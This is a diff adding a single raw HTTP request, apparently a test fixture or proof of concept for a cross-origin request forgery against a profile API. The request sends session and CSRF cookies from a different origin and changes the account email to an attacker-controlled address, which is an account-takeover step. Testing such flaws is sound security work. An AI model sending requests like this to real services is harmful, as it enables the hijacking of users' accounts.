@@ -1,0 +1,8 @@
+PATCH /api/profile HTTP/1.1
+Host: 127.0.0.1:8000
+Origin: http://localhost:8001
+Referer: http://localhost:8001/
+Cookie: csrftoken=9ytEwWXPmfACGkaCleJvnKl1zLr9VsRx; sessionid=d5wlb995p2ycq671xx60vwthfwrwlepb
+Content-Type: application/json
+
+{"email": "recovery@attacker.example"}
